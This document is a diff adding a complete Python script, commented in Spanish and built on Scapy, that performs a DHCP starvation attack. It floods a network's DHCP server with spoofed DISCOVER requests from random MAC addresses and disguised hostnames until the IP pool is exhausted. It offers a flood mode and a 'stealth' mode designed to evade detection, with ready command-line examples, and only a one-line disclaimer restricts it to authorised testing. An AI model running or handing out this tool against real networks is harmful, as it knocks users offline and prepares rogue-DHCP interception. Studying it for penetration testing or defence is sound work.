@@ -1,0 +1,212 @@
+#!/usr/bin/env python3
+"""
+DHCP Starvation Attack Script
+Consume todas las direcciones IP disponibles del servidor DHCP objetivo.
+Uso exclusivo para pruebas de penetración autorizadas.
+"""
+
+from scapy.all import *
+import argparse
+import sys
+import random
+import time
+import threading
+from datetime import datetime
+
+class DHCPStarvation:
+    def __init__(self, interface, delay=0.1, verbose=True):
+        self.interface = interface
+        self.delay = delay
+        self.verbose = verbose
+        self.mac_prefixes = [
+            "00:0c:29",  # VMware
+            "00:50:56",  # VMware
+            "08:00:27",  # VirtualBox
+            "52:54:00",  # QEMU/KVM
+            "00:16:3e",  # Xen
+            "00:1b:21",  # Intel
+            "00:26:bb",  # Apple
+        ]
+        self.acquired_ips = []
+        self.request_count = 0
+        self.lock = threading.Lock()
+        self.running = True
+
+    def generate_mac(self):
+        """Genera una dirección MAC aleatoria"""
+        prefix = random.choice(self.mac_prefixes)
+        return f"{prefix}:{random.randint(0,255):02x}:{random.randint(0,255):02x}:{random.randint(0,255):02x}"
+
+    def generate_hostname(self):
+        """Genera un hostname aleatorio para parecer legítimo"""
+        prefixes = ['android', 'iphone', 'desktop', 'laptop', 'printer', 'tv', 'ipad']
+        suffix = ''.join(random.choices('abcdef0123456789', k=6))
+        return f"{random.choice(prefixes)}-{suffix}"
+
+    def create_discover(self, mac):
+        """Crea un paquete DHCP DISCOVER"""
+        hostname = self.generate_hostname()
+        
+        pkt = Ether(src=mac, dst="ff:ff:ff:ff:ff:ff") / \
+              IP(src="0.0.0.0", dst="255.255.255.255") / \
+              UDP(sport=68, dport=67) / \
+              BOOTP(op=1,  # Request
+                    chaddr=bytes.fromhex(mac.replace(":", "")),
+                    xid=random.randint(0, 0xFFFFFFFF),
+                    flags=0x8000) / \
+              DHCP(options=[('message-type', 'discover'),
+                           ('max_dhcp_size', 1500),
+                           ('client_id', b'\x01' + bytes.fromhex(mac.replace(":", ""))),
+                           ('param_req_list', [1, 3, 6, 15, 31, 33, 43, 44, 46, 47, 121]),
+                           ('hostname', hostname),
+                           ('end')])
+        return pkt
+
+    def send_discover(self):
+        """Envía un único paquete DHCP DISCOVER"""
+        mac = self.generate_mac()
+        pkt = self.create_discover(mac)
+        
+        try:
+            sendp(pkt, iface=self.interface, verbose=0)
+            with self.lock:
+                self.request_count += 1
+            if self.verbose:
+                print(f"[+] DISCOVER enviado | MAC: {mac} | Total: {self.request_count}")
+        except Exception as e:
+            print(f"[-] Error enviando paquete: {e}")
+
+    def starvation_flood(self):
+        """Modo flood continuo - máxima velocidad"""
+        print(f"[*] Iniciando DHCP Starvation FLOOD en {self.interface}")
+        print(f"[*] Presiona Ctrl+C para detener...\n")
+        
+        while self.running:
+            self.send_discover()
+            time.sleep(self.delay)
+
+    def starvation_stealth(self, count=50):
+        """Modo sigiloso - intervalos aleatorios para evadir detección"""
+        print(f"[*] Iniciando DHCP Starvation STEALTH en {self.interface}")
+        print(f"[*] Enviando {count} solicitudes con intervalos aleatorios...\n")
+        
+        for i in range(count):
+            if not self.running:
+                break
+            self.send_discover()
+            # Intervalo aleatorio entre 1 y 5 segundos
+            time.sleep(random.uniform(1, 5))
+
+    def listen_for_offers(self):
+        """Escucha respuestas DHCPOFFER para verificar éxito"""
+        def handle_packet(pkt):
+            if DHCP in pkt and pkt[DHCP].options[0][1] == 2:  # DHCPOFFER
+                offered_ip = pkt[BOOTP].yiaddr
+                server_ip = pkt[IP].src
+                with self.lock:
+                    if offered_ip not in self.acquired_ips:
+                        self.acquired_ips.append(offered_ip)
+                        print(f"[+] IP ofrecida por {server_ip}: {offered_ip} | "
+                              f"Total IPs adquiridas: {len(self.acquired_ips)}")
+
+        sniff(iface=self.interface, 
+              filter="udp and port 68", 
+              prn=handle_packet,
+              store=0)
+
+    def run(self, mode="flood", count=50):
+        """Ejecuta el ataque en el modo especificado"""
+        # Iniciar thread de escucha en segundo plano
+        listener = threading.Thread(target=self.listen_for_offers)
+        listener.daemon = True
+        listener.start()
+
+        try:
+            if mode == "flood":
+                self.starvation_flood()
+            elif mode == "stealth":
+                self.starvation_stealth(count)
+            else:
+                print("[-] Modo no válido. Use 'flood' o 'stealth'")
+        except KeyboardInterrupt:
+            self.stop()
+
+    def stop(self):
+        """Detiene el ataque y muestra estadísticas"""
+        self.running = False
+        print(f"\n\n{'='*50}")
+        print(f"ATAQUE DETENIDO")
+        print(f"{'='*50}")
+        print(f"Total de solicitudes enviadas: {self.request_count}")
+        print(f"IPs ofrecidas por el servidor: {len(self.acquired_ips)}")
+        if self.acquired_ips:
+            print(f"Rango de IPs adquiridas: {min(self.acquired_ips)} - {max(self.acquired_ips)}")
+        print(f"{'='*50}")
+
+def check_root():
+    """Verifica privilegios de root"""
+    if os.geteuid() != 0:
+        print("[-] Este script requiere privilegios de root/administrador")
+        print("    Ejecuta: sudo python3 dhcp_starvation.py ...")
+        sys.exit(1)
+
+def main():
+    parser = argparse.ArgumentParser(
+        description='DHCP Starvation Attack - Agota el pool de IPs del servidor DHCP',
+        formatter_class=argparse.RawDescriptionHelpFormatter,
+        epilog="""
+Ejemplos:
+  Modo flood (rápido, detectable):
+    sudo python3 dhcp_starvation.py -i eth0
+  
+  Modo sigiloso (lento, sigiloso):
+    sudo python3 dhcp_starvation.py -i eth0 -m stealth -c 100
+  
+  Flood con delay personalizado:
+    sudo python3 dhcp_starvation.py -i eth0 -d 0.05
+  
+  Modo silencioso:
+    sudo python3 dhcp_starvation.py -i eth0 -q
+        """
+    )
+    
+    parser.add_argument('-i', '--interface', required=True,
+                       help='Interfaz de red a utilizar (ej: eth0, wlan0)')
+    parser.add_argument('-m', '--mode', choices=['flood', 'stealth'], default='flood',
+                       help='Modo de operación: flood (rápido) o stealth (sigiloso)')
+    parser.add_argument('-c', '--count', type=int, default=50,
+                       help='Número de solicitudes en modo stealth (default: 50)')
+    parser.add_argument('-d', '--delay', type=float, default=0.1,
+                       help='Delay entre solicitudes en segundos (default: 0.1)')
+    parser.add_argument('-q', '--quiet', action='store_true',
+                       help='Modo silencioso (menos output)')
+    
+    args = parser.parse_args()
+    
+    # Verificar root
+    check_root()
+    
+    # Verificar que la interfaz existe
+    if args.interface not in get_if_list():
+        print(f"[-] Interfaz {args.interface} no encontrada")
+        print(f"    Interfaces disponibles: {', '.join(get_if_list())}")
+        sys.exit(1)
+    
+    # Banner
+    print(f"""
+{'='*60}
+  DHCP STARVATION ATTACK
+{'='*60}
+  Interfaz:    {args.interface}
+  Modo:        {args.mode}
+  Delay:       {args.delay}s
+  Inicio:      {datetime.now().strftime('%Y-%m-%d %H:%M:%S')}
+{'='*60}
+    """)
+    
+    # Iniciar ataque
+    attacker = DHCPStarvation(args.interface, args.delay, not args.quiet)
+    attacker.run(args.mode, args.count)
+
+if __name__ == "__main__":
+    main()
